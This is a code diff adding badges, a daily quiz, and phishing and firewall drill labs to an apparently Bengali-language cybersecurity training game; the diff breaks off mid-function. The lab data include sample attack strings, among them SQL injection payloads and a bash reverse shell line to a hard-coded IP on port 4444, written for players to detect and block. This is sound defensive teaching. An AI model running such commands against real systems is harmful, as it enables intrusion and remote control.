@@ -598,6 +598,8 @@ let state = {
     xp: parseInt(localStorage.getItem('cyber_xp')) || 0,
     trophies: parseInt(localStorage.getItem('cyber_trophies')) || 100,
     rank: 'Script Kiddie',
+    badges: JSON.parse(localStorage.getItem('cyber_badges') || '["recruit_2026"]'),
+    lastDailyChallengeDate: localStorage.getItem('cyber_daily_date') || null,
     battles: { total: 0, wins: 0, losses: 0, winStreak: 0 }
   },
   activeTab: 'training',
@@ -631,6 +633,7 @@ document.addEventListener('DOMContentLoaded', () => {
   syncLocalProfileHUD();
   checkAndFetchServerProfile();
   renderTrainingPathway();
+  initDailyThreatChallenge();
   checkCombatGate();
 
   // If user is currently guest/unregistered, open friendly Welcome/Auth modal after brief pause
@@ -640,13 +643,17 @@ document.addEventListener('DOMContentLoaded', () => {
     }, 600);
   }
 
-  // Handle URL query invite parameter (e.g. ?room=CYBER-4821)
+  // Handle URL query parameters (?room=... or ?cert=...)
   const urlParams = new URLSearchParams(window.location.search);
   const qRoom = urlParams.get('room');
   if (qRoom) {
     switchMainTab('battle');
     document.getElementById('joinRoomCodeInput').value = qRoom;
     setTimeout(() => joinPrivateRoom(), 500);
+  }
+  const qCert = urlParams.get('cert');
+  if (qCert) {
+    setTimeout(() => verifyCertificateByCode(qCert), 400);
   }
 });
 
@@ -671,6 +678,11 @@ function switchMainTab(tab) {
     termBtn.className = tab === 'terminal' ? 'px-3.5 py-2 rounded-xl bg-cyan-500 text-slate-950 font-bold transition-all flex items-center gap-1.5' : 'px-3.5 py-2 rounded-xl text-slate-400 hover:text-white hover:bg-slate-900 transition-all flex items-center gap-1.5';
   }
 
+  const labsBtn = document.getElementById('tabLabsBtn');
+  if (labsBtn) {
+    labsBtn.className = tab === 'labs' ? 'px-3.5 py-2 rounded-xl bg-cyan-500 text-slate-950 font-bold transition-all flex items-center gap-1.5' : 'px-3.5 py-2 rounded-xl text-slate-400 hover:text-white hover:bg-slate-900 transition-all flex items-center gap-1.5';
+  }
+
   // Views
   document.getElementById('viewTraining').classList.toggle('hidden', tab !== 'training');
   document.getElementById('viewBattle').classList.toggle('hidden', tab !== 'battle');
@@ -680,11 +692,14 @@ function switchMainTab(tab) {
   if (viewComms) viewComms.classList.toggle('hidden', tab !== 'comms');
   const viewTerminal = document.getElementById('viewTerminal');
   if (viewTerminal) viewTerminal.classList.toggle('hidden', tab !== 'terminal');
+  const viewLabs = document.getElementById('viewLabs');
+  if (viewLabs) viewLabs.classList.toggle('hidden', tab !== 'labs');
 
   if (tab === 'comms') initCommsHub();
   else stopCommsPolling();
 
   if (tab === 'terminal') initTerminal();
+  if (tab === 'labs') initLabsView();
   if (tab === 'battle') checkCombatGate();
   if (tab === 'profile') renderProfileStats();
   if (tab === 'leaderboard') fetchTrophyLeaderboard();
@@ -1707,6 +1722,8 @@ function applySignedInProfile(profile) {
     xp: profile.xp || 0,
     trophies: profile.trophies || 100,
     rank: profile.rank || 'Script Kiddie',
+    badges: profile.badges || ['recruit_2026'],
+    lastDailyChallengeDate: profile.lastDailyChallengeDate || null,
     battles: profile.battles || { total: 0, wins: 0, losses: 0 }
   };
 
@@ -1714,6 +1731,7 @@ function applySignedInProfile(profile) {
   syncLocalProfileHUD();
   closeAuthModal();
   checkCombatGate();
+  initDailyThreatChallenge();
   renderProfileStats();
 
   sounds.correct();
@@ -1795,6 +1813,7 @@ async function checkAndFetchServerProfile() {
         state.account.level4Completed = data.profile.level4Completed;
         state.account.rank = data.profile.rank;
         state.account.battles = data.profile.battles;
+        if (Array.isArray(data.profile.badges)) state.account.badges = data.profile.badges;
         saveLocalAccount();
         saveAccountToLocalVault(state.account);
         syncLocalProfileHUD();
@@ -1826,6 +1845,8 @@ function saveLocalAccount() {
   localStorage.setItem('cyber_missions', JSON.stringify(state.account.completedMissions));
   localStorage.setItem('cyber_xp', state.account.xp);
   localStorage.setItem('cyber_trophies', state.account.trophies);
+  if (state.account.badges) localStorage.setItem('cyber_badges', JSON.stringify(state.account.badges));
+  if (state.account.lastDailyChallengeDate) localStorage.setItem('cyber_daily_date', state.account.lastDailyChallengeDate);
 }
 
 function syncLocalProfileHUD() {
@@ -1904,6 +1925,8 @@ function renderProfileStats() {
   const rate = b.total > 0 ? Math.round((b.wins / b.total) * 100) : 0;
   document.getElementById('profWinRate').textContent = `${rate}%`;
   document.getElementById('profMissions').textContent = `${state.account.completedMissions.length} / 20`;
+
+  renderProfileBadges();
 
   // Render recent matches
   const matchHist = b.matchHistory || [];
@@ -3407,6 +3430,557 @@ function copyCertVerificationLink() {
   });
 }
 
+// ============ ACHIEVEMENT BADGES SHOWCASE ============
+const ACHIEVEMENT_BADGES = [
+  { id: 'recruit_2026', icon: '🔰', name: 'Cyber Recruit', desc: 'Joined CyberGameS' },
+  { id: 'daily_hunter', icon: '⚡', name: 'Daily Hunter', desc: 'Solved Daily Threat Challenge' },
+  { id: 'phish_slayer', icon: '🕵️', name: 'Phish Slayer', desc: '4+/5 in Phishing Detective' },
+  { id: 'firewall_guardian', icon: '🧱', name: 'Firewall Guardian', desc: '5+/6 in Firewall Filter' },
+  { id: 'combat_license', icon: '🛡️', name: 'Combat Licensed', desc: 'Unlocked Level 5 1v1 Arena' },
+  { id: 'streak_3d', icon: '🔥', name: '3-Day Streak', desc: '3 consecutive days active' },
+  { id: 'streak_7d', icon: '💎', name: '7-Day Defender', desc: '7 consecutive days active' },
+  { id: 'streak_30d', icon: '👑', name: '30-Day Legend', desc: '30 consecutive days active' }
+];
+
+function renderProfileBadges() {
+  const grid = document.getElementById('profBadgesGrid');
+  const countEl = document.getElementById('profBadgesCount');
+  if (!grid) return;
+
+  const unlocked = new Set(state.account.badges || ['recruit_2026']);
+  if (state.account.level4Completed) unlocked.add('combat_license');
+  const unlockedCount = ACHIEVEMENT_BADGES.filter(b => unlocked.has(b.id)).length;
+  if (countEl) countEl.textContent = `${unlockedCount} / ${ACHIEVEMENT_BADGES.length} Unlocked`;
+
+  grid.innerHTML = ACHIEVEMENT_BADGES.map((b) => {
+    const has = unlocked.has(b.id);
+    return `
+      <div class="p-2.5 rounded-xl border ${has ? 'bg-cyan-500/10 border-cyan-500/40' : 'bg-slate-950/60 border-slate-800 opacity-50'} flex items-center gap-2.5">
+        <div class="w-9 h-9 rounded-lg flex items-center justify-center text-xl ${has ? 'bg-cyan-500/20' : 'bg-slate-900 grayscale'}">${b.icon}</div>
+        <div class="min-w-0">
+          <div class="font-bold text-[11px] ${has ? 'text-white' : 'text-slate-400'} truncate">${b.name}</div>
+          <div class="text-[9px] text-slate-400 truncate">${has ? '✅ Unlocked' : b.desc}</div>
+        </div>
+      </div>
+    `;
+  }).join('');
+}
+
+async function awardServerOrLocalBonus({ xpEarned, badgeId, dailyChallengeDate = null }) {
+  if (!state.account.badges) state.account.badges = ['recruit_2026'];
+
+  if (state.account.username && !state.account.username.startsWith('Guest_')) {
+    try {
+      const res = await fetch(API_BASE + '/api/cyber/challenge/award', {
+        method: 'POST',
+        headers: { 'Content-Type': 'application/json' },
+        body: JSON.stringify({
+          username: state.account.username,
+          xpEarned,
+          badgeId,
+          dailyChallengeDate
+        })
+      });
+      const data = await res.json();
+      if (data.success && data.profile) {
+        state.account.xp = data.profile.xp;
+        state.account.rank = data.profile.rank;
+        state.account.badges = data.profile.badges || state.account.badges;
+        state.account.lastDailyChallengeDate = data.profile.lastDailyChallengeDate || dailyChallengeDate;
+        saveLocalAccount();
+        saveAccountToLocalVault(state.account);
+        syncLocalProfileHUD();
+        renderProfileStats();
+        return data;
+      }
+    } catch (e) {}
+  }
+
+  // Offline/Guest fallback
+  if (dailyChallengeDate && state.account.lastDailyChallengeDate === dailyChallengeDate) {
+    return { success: true, alreadyClaimed: true };
+  }
+  state.account.xp = (state.account.xp || 0) + xpEarned;
+  if (dailyChallengeDate) state.account.lastDailyChallengeDate = dailyChallengeDate;
+  if (badgeId && !state.account.badges.includes(badgeId)) state.account.badges.push(badgeId);
+  saveLocalAccount();
+  syncLocalProfileHUD();
+  renderProfileStats();
+  return { success: true, alreadyClaimed: false, xpAwarded: xpEarned };
+}
+
+// ============ DAILY THREAT CHALLENGE ============
+const DAILY_THREATS = [
+  {
+    title: "Suspicious bKash / MFS Cash-Out Alert Scam",
+    scenario: "একজন ব্যবহারকারীর ফোনে +88017XXXX থেকে SMS এসেছে: 'আপনার বিকাশ একাউন্ট সাসপেন্ড হয়েছে, সচল রাখতে নিচের bit.ly/bkash-verify লিংকে পিন ও OTP দিন'। সিকিউরিটি এনালিস্ট হিসেবে করণীয় কী?",
+    options: [
+      "দ্রুত লিংকে ক্লিক করে পিন যাচাই করা",
+      "এটি নিশ্চিত Smishing/Phishing — লিংক ব্লক করে অফিসিয়াল 16247-এ রিপোর্ট করা এবং কখনো OTP/PIN না দেওয়া",
+      "লিংকটি বন্ধুদের ফরোয়ার্ড করা",
+      "পিন বদলে ১২৩৪ করা"
+    ],
+    correct: 1,
+    explanation: "ব্যাংক বা MFS কখনোই থার্ড-পার্টি শর্ট লিংকের মাধ্যমে PIN বা OTP চায় না।"
+  },
+  {
+    title: "Production Server Exposed .env File",
+    scenario: "অটোমেটেড স্ক্যানে দেখা গেল আপনার ওয়েব সার্ভারের `https://example.com/.env` ফাইলটি পাবলিকলি ডাউনলোড করা যাচ্ছে এবং সেখানে Database ও API Secret Key আছে। প্রথম পদক্ষেপ কী?",
+    options: [
+      "শুধু .env ফাইল হাইড করলেই যথেষ্ট",
+      "ফাইলটি ওয়েব রুট থেকে সরিয়ে সব এক্সপোজড API/DB কী তৎক্ষণাৎ Rotate (নতুন তৈরি) করা",
+      "সার্ভার রিস্টার্ট করে ঘুমানো",
+      "পাসওয়ার্ড পরিবর্তন না করে ফাইলের নাম বদলানো"
+    ],
+    correct: 1,
+    explanation: "একবার Secret Key লিক হয়ে গেলে ফাইল সরালেও আক্রমণকারী ইতিমধ্যে কী কপি করে থাকতে পারে — তাই Key Rotation বাধ্যতামূলক।"
+  },
+  {
+    title: "SQL Injection Attempt Detected in Auth Logs",
+    scenario: "সার্ভার লগে লগইন ইনপুটে `' OR '1'='1' --` পেলোড পাওয়া গেছে। কোড লেভেলে স্থায়ী সমাধান কোনটি?",
+    options: [
+      "Parameterized Queries / Prepared Statements ব্যবহার করা",
+      "লগইন বাটন মুছে ফেলা",
+      "HTTP 500 error মেসেজে পুরো SQL query প্রিন্ট করা",
+      "পাসওয়ার্ড প্লেইনটেক্সটে রাখা"
+    ],
+    correct: 0,
+    explanation: "Prepared Statements ব্যবহার করলে ইউজার ইনপুট কখনো SQL কমান্ড হিসেবে এক্সিকিউট হয় না।"
+  },
+  {
+    title: "Ransomware Lateral Movement Prevention",
+    scenario: "অফিসের একটি কম্পিউটারে Ransomware ফাইল এনক্রিপ্ট করা শুরু করেছে। নেটওয়ার্কের বাকি পিসিগুলো বাঁচাতে সাথে সাথে কী করবেন?",
+    options: [
+      "সবগুলো USB ড্রাইভ পিসিগুলোতে লাগানো",
+      "আক্রান্ত মেশিনটি নেটওয়ার্ক/Wi-Fi/LAN থেকে বিচ্ছিন্ন (Isolate) করে IR টিমকে জানানো",
+      "টাকা পাঠিয়ে ডিক্রিপশন কী চাওয়া",
+      "সকল স্টাফকে একই ফোল্ডার শেয়ার করতে বলা"
+    ],
+    correct: 1,
+    explanation: "Network Isolation সাথে সাথে করলে SMB/LAN দিয়ে অন্যান্য ডিভাইসে র‍্যানসমওয়্যার ছড়ানো বন্ধ হয়।"
+  }
+];
+
+function getTodayUtcKey() {
+  return new Date().toISOString().split('T')[0];
+}
+
+function getTodaysThreatQuestion() {
+  const now = new Date();
+  const dayIndex = Math.floor(now.getTime() / 86400000);
+  return DAILY_THREATS[dayIndex % DAILY_THREATS.length];
+}
+
+function initDailyThreatChallenge() {
+  const titleEl = document.getElementById('dailyThreatTitle');
+  const scenarioEl = document.getElementById('dailyThreatScenario');
+  const optsEl = document.getElementById('dailyThreatOptions');
+  const dateEl = document.getElementById('dailyThreatDateBadge');
+  const resEl = document.getElementById('dailyThreatResult');
+  if (!titleEl || !optsEl) return;
+
+  const today = getTodayUtcKey();
+  const q = getTodaysThreatQuestion();
+  if (dateEl) dateEl.textContent = today;
+  titleEl.textContent = q.title;
+  scenarioEl.textContent = q.scenario;
+
+  const alreadyDone = state.account.lastDailyChallengeDate === today;
+  if (alreadyDone) {
+    optsEl.innerHTML = '';
+    if (resEl) {
+      resEl.className = 'p-3 rounded-xl border border-emerald-500/40 bg-emerald-500/10 text-emerald-300 text-xs';
+      resEl.textContent = `✅ আজকের Daily Threat Challenge সম্পন্ন হয়েছে! (+75 XP & Daily Hunter ব্যাজ অর্জিত) — আগামীকাল নতুন চ্যালেঞ্জ আসবে।`;
+      resEl.classList.remove('hidden');
+    }
+    return;
+  }
+
+  if (resEl) resEl.classList.add('hidden');
+  optsEl.innerHTML = q.options.map((opt, idx) => `
+    <button type="button" onclick="answerDailyThreat(${idx})" class="text-left p-2.5 rounded-xl bg-slate-900/90 border border-slate-700 hover:border-amber-400 text-slate-200 transition-all">
+      <strong class="text-amber-400 mr-1.5">${String.fromCharCode(65 + idx)}.</strong> ${opt}
+    </button>
+  `).join('');
+}
+
+async function answerDailyThreat(idx) {
+  const q = getTodaysThreatQuestion();
+  const today = getTodayUtcKey();
+  const resEl = document.getElementById('dailyThreatResult');
+  const optsEl = document.getElementById('dailyThreatOptions');
+
+  if (idx === q.correct) {
+    sounds.correct();
+    triggerConfetti();
+    const awardRes = await awardServerOrLocalBonus({
+      xpEarned: 75,
+      badgeId: 'daily_hunter',
+      dailyChallengeDate: today
+    });
+    if (optsEl) optsEl.innerHTML = '';
+    if (resEl) {
+      resEl.className = 'p-3 rounded-xl border border-emerald-500/40 bg-emerald-500/15 text-emerald-300 text-xs';
+      resEl.textContent = awardRes.alreadyClaimed
+        ? `✅ আজকের চ্যালেঞ্জ আগেই সলভ হয়েছে! ব্যাখ্যা: ${q.explanation}`
+        : `🎉 সঠিক উত্তর! +75 XP এবং 🎖️ Daily Hunter ব্যাজ অর্জিত হয়েছে! ব্যাখ্যা: ${q.explanation}`;
+      resEl.classList.remove('hidden');
+    }
+  } else {
+    sounds.wrong();
+    if (resEl) {
+      resEl.className = 'p-3 rounded-xl border border-rose-500/40 bg-rose-500/15 text-rose-300 text-xs';
+      resEl.textContent = '❌ ভুল সিদ্ধান্ত! আরেকবার লক্ষ্য করে নিরাপদ সিকিউরিটি অপশনটি বেছে নিন।';
+      resEl.classList.remove('hidden');
+    }
+  }
+}
+
+// ============ INTERACTIVE DEFENSE LABS (PHISHING + FIREWALL) ============
+const PHISHING_SAMPLES = [
+  {
+    sender: 'security-alert@bkash-support-bd.xyz',
+    subject: 'URGENT: Your bKash Account Will Be Locked in 1 Hour!',
+    body: 'প্রিয় গ্রাহক, আপনার অ্যাকাউন্ট যাচাই করতে অবিলম্বে নিচের লিংকে আপনার মোবাইল নাম্বার, পিন এবং OTP প্রদান করুন।',
+    url: 'http://bkash-support-bd.xyz/login/otp-verify',
+    isPhish: true,
+    reason: 'অফিসিয়াল ডোমেইন bkash.com নয় (.xyz স্পুফ ডোমেইন) এবং PIN/OTP চাওয়া হচ্ছে।'
+  },
+  {
+    sender: 'noreply@github.com',
+    subject: '[GitHub] New personal access token (classic) added',
+    body: 'A new fine-grained personal access token was added to your account. If you recognize this activity, no action is needed.',
+    url: 'https://github.com/settings/tokens',
+    isPhish: false,
+    reason: 'সঠিক অফিসিয়াল github.com ডোমেইন এবং HTTPS সুরক্ষিত সেটিংস লিংক।'
+  },
+  {
+    sender: 'admin@micros0ft-verify.com',
+    subject: 'Password Expired Today — Immediate Action Required',
+    body: 'Your university Outlook password expired. Click immediately to retain mailbox access or files will be deleted.',
+    url: 'https://micros0ft-verify.com/o365-auth',
+    isPhish: true,
+    reason: 'Lookalike টাইপো ডোমেইন "micros0ft" (o এর বদলে 0) এবং ভয় দেখিয়ে তাড়াহুড়ো করানো হচ্ছে।'
+  },
+  {
+    sender: 'billing@cloudflare.com',
+    subject: 'Your Cloudflare Invoice #CF-99210 is Ready',
+    body: 'Hello, your monthly Cloudflare free plan summary is ready inside your dashboard.',
+    url: 'https://dash.cloudflare.com/billing',
+    isPhish: false,
+    reason: 'অফিসিয়াল cloudflare.com ডোমেইন এবং কোনো পাসওয়ার্ড/OTP চাওয়া হয়নি।'
+  },
+  {
+    sender: 'winner@nagad-prize-bd.top',
+    subject: 'অভিনন্দন! আপনি ৫০,০০০ টাকা লটারি জিতেছেন!',
+    body: 'টাকা রিসিভ করতে আপনার Nagad অ্যাকাউন্ট ব্যালেন্সসহ পিন দিয়ে ফর্ম পূরণ করুন।',
+    url: 'http://nagad-prize-bd.top/claim-bonus',
+    isPhish: true,
+    reason: 'ফেক লটারির প্রলোভন, অবিশ্বস্ত .top ডোমেইন ও পিন চুরির চেষ্টা।'
+  }
+];
+
+const FIREWALL_PACKETS = [
+  { src: '185.220.101.45', port: '443', proto: 'HTTPS', payload: 'GET /api/login?user=admin\' UNION SELECT username,pinHash FROM users--', action: 'DROP', reason: 'SQL Injection পেলোড (UNION SELECT) শনাক্ত হয়েছে — অবিলম্বে DROP করতে হবে!' },
+  { src: '103.145.72.18', port: '443', proto: 'HTTPS', payload: 'GET /index.html HTTP/2 (TLS 1.3 Valid Certificate)', action: 'ALLOW', reason: 'স্বাভাবিক এনক্রিপ্টেড HTTPS ওয়েব রিকোয়েস্ট।' },
+  { src: '45.155.205.91', port: '22', proto: 'SSH', payload: '480 failed password attempts for user "root" in 15 seconds', action: 'DROP', reason: 'SSH Brute-Force অ্যাটাক — IP ব্লক (DROP) করা জরুরি!' },
+  { src: '192.168.1.50', port: '53', proto: 'DNS/UDP', payload: 'Standard DNS A-record query for github.com', action: 'ALLOW', reason: 'নিরাপদ লোকাল নেটওয়ার্ক DNS রিজলভ রিকোয়েস্ট।' },
+  { src: '91.240.118.22', port: '4444', proto: 'TCP', payload: 'Outbound shell beacon: /bin/sh -i >& /dev/tcp/91.240.118.22/4444 0>&1', action: 'DROP', reason: 'Meterpreter / Bash Reverse Shell ট্র্যাফিক! পোর্ট 4444 C2 কমিউনিকেশন।' },
+  { src: '172.16.0.12', port: '8080', proto: 'HTTP', payload: 'POST /api/health-check { "status": "ok" } (Internal Monitoring)', action: 'ALLOW', reason: 'অভ্যন্তরীণ হেলথ-চেক মনিটরিং ট্র্যাফিক।' }
+];
+
+let labState = {
+  phishIndex: 0,
+  phishScore: 0,
+  phishLocked: false,
+  fwIndex: 0,
+  fwScore: 0,
+  fwLocked: false
+};
+
+function initLabsView() {
+  startPhishingLab();
+  startFirewallLab();
+}
+
+function switchLabSimulator(mode) {
+  sounds.click();
+  const isPhish = mode === 'phishing';
+  document.getElementById('labPhishingPanel').classList.toggle('hidden', !isPhish);
+  document.getElementById('labFirewallPanel').classList.toggle('hidden', isPhish);
+  document.getElementById('labModePhishBtn').className = isPhish
+    ? 'px-3.5 py-2 rounded-xl bg-cyan-500 text-slate-950 font-bold'
+    : 'px-3.5 py-2 rounded-xl bg-slate-900 border border-slate-700 text-slate-300 font-bold';
+  document.getElementById('labModeFirewallBtn').className = !isPhish
+    ? 'px-3.5 py-2 rounded-xl bg-emerald-500 text-slate-950 font-bold'
+    : 'px-3.5 py-2 rounded-xl bg-slate-900 border border-slate-700 text-slate-300 font-bold';
+}
+
+function startPhishingLab() {
+  labState.phishIndex = 0;
+  labState.phishScore = 0;
+  labState.phishLocked = false;
+  const ctrl = document.getElementById('phishControls');
+  const fin = document.getElementById('phishFinishBox');
+  const fb = document.getElementById('phishFeedbackBox');
+  if (ctrl) ctrl.classList.remove('hidden');
+  if (fin) fin.classList.add('hidden');
+  if (fb) fb.classList.add('hidden');
+  renderPhishingRound();
+}
+
+function renderPhishingRound() {
+  const item = PHISHING_SAMPLES[labState.phishIndex];
+  if (!item) return;
+  document.getElementById('phishRoundBadge').textContent = `Round ${labState.phishIndex + 1} / ${PHISHING_SAMPLES.length}`;
+  document.getElementById('phishScoreBadge').textContent = `Score: ${labState.phishScore}`;
+  document.getElementById('phishSender').textContent = item.sender;
+  document.getElementById('phishSubject').textContent = item.subject;
+  document.getElementById('phishBody').textContent = item.body;
+  document.getElementById('phishHoverUrl').textContent = item.url;
+}
+
+async function answerPhishingRound(guessPhish) {
+  if (labState.phishLocked) return;
+  labState.phishLocked = true;
+  const item = PHISHING_SAMPLES[labState.phishIndex];
+  const fb = document.getElementById('phishFeedbackBox');
+  const isRight = guessPhish === item.isPhish;
+
+  if (isRight) {
+    labState.phishScore++;
+    sounds.correct();
+    fb.className = 'p-3 rounded-xl border border-emerald-500/40 bg-emerald-500/10 text-emerald-300 text-xs';
+    fb.textContent = `✅ সঠিক বিশ্লেষণ! ${item.reason}`;
+  } else {
+    sounds.wrong();
+    fb.className = 'p-3 rounded-xl border border-rose-500/40 bg-rose-500/10 text-rose-300 text-xs';
+    fb.textContent = `❌ ভুল হয়েছে! ${item.reason}`;
+  }
+  fb.classList.remove('hidden');
+  document.getElementById('phishScoreBadge').textContent = `Score: ${labState.phishScore}`;
+
+  setTimeout(async () => {
+    labState.phishIndex++;
+    labState.phishLocked = false;
+    if (labState.phishIndex >= PHISHING_SAMPLES.length) {
+      document.getElementById('phishControls').classList.add('hidden');
+      document.getElementById('phishFinishBox').classList.remove('hidden');
+      const earnedXp = labState.phishScore * 12;
+      const unlockBadge = labState.phishScore >= 4 ? 'phish_slayer' : null;
+      await awardServerOrLocalBonus({ xpEarned: earnedXp, badgeId: unlockBadge });
+      if (unlockBadge) triggerConfetti();
+      document.getElementById('phishSummaryText').textContent =
+        `🎯 ড্রিল সম্পন্ন! স্কোর: ${labState.phishScore}/${PHISHING_SAMPLES.length} (+${earnedXp} XP${unlockBadge ? ' + 🕵️ Phish Slayer ব্যাজ আনলকড!' : ''})`;
+    } else {
+      fb.classList.add('hidden');
+      renderPhishingRound();
+    }
+  }, 1400);
+}
+
+function startFirewallLab() {
+  labState.fwIndex = 0;
+  labState.fwScore = 0;
+  labState.fwLocked = false;
+  const ctrl = document.getElementById('fwControls');
+  const fin = document.getElementById('fwFinishBox');
+  const fb = document.getElementById('fwFeedbackBox');
+  if (ctrl) ctrl.classList.remove('hidden');
+  if (fin) fin.classList.add('hidden');
+  if (fb) fb.classList.add('hidden');
+  renderFirewallRound();
+}
+
+function renderFirewallRound() {
+  const pkt = FIREWALL_PACKETS[labState.fwIndex];
+  if (!pkt) return;
+  document.getElementById('fwRoundBadge').textContent = `Packet ${labState.fwIndex + 1} / ${FIREWALL_PACKETS.length}`;
+  document.getElementById('fwScoreBadge').textContent = `Score: ${labState.fwScore}`;
+  document.getElementById('fwSrcIp').textContent = pkt.src;
+  document.getElementById('fwDestPort').textContent = pkt.port;
+  document.getElementById('fwProtocol').textContent = pkt.proto;
+  document.getElementById('fwPayload').textContent = pkt.payload;
+}
+
+async function answerFirewallRound(choice) {
+  if (labState.fwLocked) return;
+  labState.fwLocked = true;
+  const pkt = FIREWALL_PACKETS[labState.fwIndex];
+  const fb = document.getElementById('fwFeedbackBox');
+  const isRight = choice === pkt.action;
+
+  if (isRight) {
+    labState.fwScore++;
+    sounds.correct();
+    fb.className = 'p-3 rounded-xl border border-emerald-500/40 bg-emerald-500/10 text-emerald-300 text-xs';
+    fb.textContent = `✅ সঠিক ফায়ারওয়াল রুল (${pkt.action})! ${pkt.reason}`;
+  } else {
+    sounds.wrong();
+    fb.className = 'p-3 rounded-xl border border-rose-500/40 bg-rose-500/10 text-rose-300 text-xs';
+    fb.textContent = `❌ ভুল রুল! সঠিক অ্যাকশন ছিল ${pkt.action}। ${pkt.reason}`;
+  }
+  fb.classList.remove('hidden');
+  document.getElementById('fwScoreBadge').textContent = `Score: ${labState.fwScore}`;
+
+  setTimeout(async () => {
+    labState.fwIndex++;
+    labState.fwLocked = false;
+    if (labState.fwIndex >= FIREWALL_PACKETS.length) {
+      document.getElementById('fwControls').classList.add('hidden');
+      document.getElementById('fwFinishBox').classList.remove('hidden');
+      const earnedXp = labState.fwScore * 10;
+      const unlockBadge = labState.fwScore >= 5 ? 'firewall_guardian' : null;
+      await awardServerOrLocalBonus({ xpEarned: earnedXp, badgeId: unlockBadge });
+      if (unlockBadge) triggerConfetti();
+      document.getElementById('fwSummaryText').textContent =
+        `🛡️ ফায়ারওয়াল সিমুলেশন সম্পন্ন! স্কোর: ${labState.fwScore}/${FIREWALL_PACKETS.length} (+${earnedXp} XP${unlockBadge ? ' + 🧱 Firewall Guardian ব্যাজ আনলকড!' : ''})`;
+    } else {
+      fb.classList.add('hidden');
+      renderFirewallRound();
+    }
+  }, 1400);
+}
+
+function escapeHtmlSafe(str) {
+  return String(str || '').replace(/[&<>"']/g, (ch) => ({
+    '&': '&amp;', '<': '&lt;', '>': '&gt;', '"': '&quot;', "'": '&#39;'
+  }[ch]));
+}
+
+// ============ PUBLIC CERTIFICATE VERIFICATION ============
+async function verifyCertificateByCode(certId) {
+  const modal = document.getElementById('verifyCertModal');
+  const box = document.getElementById('verifyCertContent');
+  if (!modal || !box) return;
+  const safeCertId = escapeHtmlSafe(certId);
+  modal.classList.remove('hidden');
+  box.innerHTML = `<div class="text-cyan-400 py-4">🔍 Verifying Credential ${safeCertId}...</div>`;
+
+  let certData = null;
+  try {
+    const res = await fetch(API_BASE + `/api/cyber/certificate/verify/${encodeURIComponent(certId.trim())}`);
+    if (res.ok) certData = await res.json();
+  } catch (e) {}
+
+  if (!certData && activeCertificateData && activeCertificateData.certId === certId.trim().toUpperCase()) {
+    certData = activeCertificateData;
+  }
+
+  if (certData && certData.username) {
+    sounds.correct();
+    box.innerHTML = `
+      <div class="text-4xl">✅</div>
+      <div class="font-orbitron font-extrabold text-base text-emerald-400">VERIFIED SENTINELX CREDENTIAL</div>
+      <div class="bg-slate-950 border border-emerald-500/40 rounded-xl p-4 text-left space-y-1.5 text-xs">
+        <div><span class="text-slate-500">Credential ID:</span> <strong class="text-cyan-300 font-orbitron">${escapeHtmlSafe(certData.certId)}</strong></div>
+        <div><span class="text-slate-500">Operative:</span> <strong class="text-white">${escapeHtmlSafe(certData.username)}</strong></div>
+        <div><span class="text-slate-500">Rank:</span> <strong class="text-amber-300">${escapeHtmlSafe(certData.rank)}</strong></div>
+        <div><span class="text-slate-500">Institution:</span> <span class="text-slate-200">${escapeHtmlSafe(certData.institution)}</span></div>
+        <div><span class="text-slate-500">Division:</span> <span class="text-slate-200">${escapeHtmlSafe(certData.division)}</span></div>
+        <div><span class="text-slate-500">XP / Trophies:</span> <span class="text-cyan-400">${Number(certData.xp) || 0} XP</span> • <span class="text-amber-400">${Number(certData.trophies) || 100} 🏆</span></div>
+      </div>
+      <button onclick="closeVerifyCertModal()" class="w-full py-2 rounded-xl bg-emerald-500 text-slate-950 font-bold">Done</button>
+    `;
+  } else {
+    sounds.wrong();
+    box.innerHTML = `
+      <div class="text-4xl">⚠️</div>
+      <div class="font-orbitron font-bold text-base text-rose-400">CREDENTIAL NOT FOUND</div>
+      <p class="text-slate-400 text-xs">Credential ID <strong class="text-white">${safeCertId}</strong> সার্ভারে পাওয়া যায়নি অথবা এটি সঠিক ফরম্যাটে নেই।</p>
+      <button onclick="closeVerifyCertModal()" class="w-full py-2 rounded-xl bg-slate-800 text-slate-200 font-bold">Close</button>
+    `;
+  }
+}
+
+function handleVerifyCertificateSubmit(e) {
+  e.preventDefault();
+  const val = document.getElementById('verifyCertInput').value.trim();
+  if (val) verifyCertificateByCode(val);
+}
+
+function closeVerifyCertModal() {
+  const modal = document.getElementById('verifyCertModal');
+  if (modal) modal.classList.add('hidden');
+}
+
+// ============ ACCOUNT VAULT EXPORT / IMPORT BACKUP ============
+function downloadVaultBackup() {
+  sounds.click();
+  if (!state.account.username || state.account.username.startsWith('Guest_')) {
+    alert('ব্যাকআপ ডাউনলোড করতে প্রথমে একটি অ্যাকাউন্ট তৈরি বা লগইন করুন!');
+    return;
+  }
+  const vault = getLocalAccountVault();
+  const key = state.account.username.toLowerCase();
+  const vaultItem = vault[key];
+  const mergedProfile = {
+    ...(vaultItem && vaultItem.profile ? vaultItem.profile : {}),
+    username: state.account.username,
+    gender: state.account.gender,
+    avatar: state.account.avatar,
+    division: state.account.division,
+    institution: state.account.institution,
+    xp: state.account.xp,
+    trophies: state.account.trophies,
+    rank: state.account.rank,
+    level4Completed: state.account.level4Completed,
+    completedMissions: state.account.completedMissions,
+    streak: state.account.streak,
+    battles: state.account.battles,
+    badges: state.account.badges,
+    lastDailyChallengeDate: state.account.lastDailyChallengeDate
+  };
+  if (vaultItem && vaultItem.pin) mergedProfile.pin = vaultItem.pin;
+  const payload = {
+    version: 'cybergames-vault-v1',
+    exportedAt: new Date().toISOString(),
+    account: mergedProfile
+  };
+  const blob = new Blob([JSON.stringify(payload, null, 2)], { type: 'application/json' });
+  const url = URL.createObjectURL(blob);
+  const a = document.createElement('a');
+  a.href = url;
+  a.download = `CyberGameS-Backup-${state.account.username}.json`;
+  a.click();
+  URL.revokeObjectURL(url);
+}
+
+async function handleImportVaultFile(file) {
+  if (!file) return;
+  try {
+    const text = await file.text();
+    const parsed = JSON.parse(text);
+    const rawEntry = parsed.account || parsed;
+    const flatAccount = (rawEntry && rawEntry.profile)
+      ? { ...rawEntry.profile, username: rawEntry.profile.username || rawEntry.username, pin: rawEntry.pin }
+      : rawEntry;
+    if (!flatAccount || !flatAccount.username) {
+      throw new Error('অকার্যকর ব্যাকআপ ফাইল! সঠিক CyberGameS-Backup-*.json ফাইল দিন।');
+    }
+
+    saveAccountToLocalVault(flatAccount, flatAccount.pin || undefined);
+    try {
+      const res = await fetch(API_BASE + '/api/cyber/vault/restore', {
+        method: 'POST',
+        headers: { 'Content-Type': 'application/json' },
+        body: JSON.stringify(flatAccount)
